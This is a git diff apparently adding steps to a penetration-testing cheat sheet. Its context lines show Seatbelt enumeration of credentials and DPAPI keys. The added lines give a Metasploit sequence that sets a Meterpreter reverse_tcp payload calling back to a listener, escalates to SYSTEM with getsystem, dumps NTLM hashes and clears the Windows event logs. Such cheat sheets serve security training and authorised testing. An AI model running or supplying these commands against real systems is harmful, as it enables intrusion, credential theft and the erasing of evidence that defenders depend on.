@@ -153,7 +153,29 @@ Seatbelt.exe -group=system
 # Gather information about ChromiumPresence, CloudCredentials, CloudSyncProviders, CredEnum, dir, DpapiMasterKeys etc.
 Seatbelt.exe -group=user
 
-# gather information about ChromiumBookmarks, ChromiumHistory, ExplicitLogonEvents, FileInfo etc.
+# Gather information about ChromiumBookmarks, ChromiumHistory, ExplicitLogonEvents, FileInfo etc.
 Seatbelt.exe -group=misc
 exit
+
+# Moves the current Meterpreter session to the background
+background
+
+# Bring background session to front
+set SESSION 1
+
+# Set and configure a payload
+set payload windows/meterpreter/reverse_tcp
+set LHOST 10.10.1.13
+set TARGET 0
+exploit 
+
+# Elevate privileges
+getsystem -t 1
+getuid
+
+# Extracts the NTLM hashes
+run post/windows/gather/smart_hashdump
+
+# Clear the event logs
+clearev
 ```
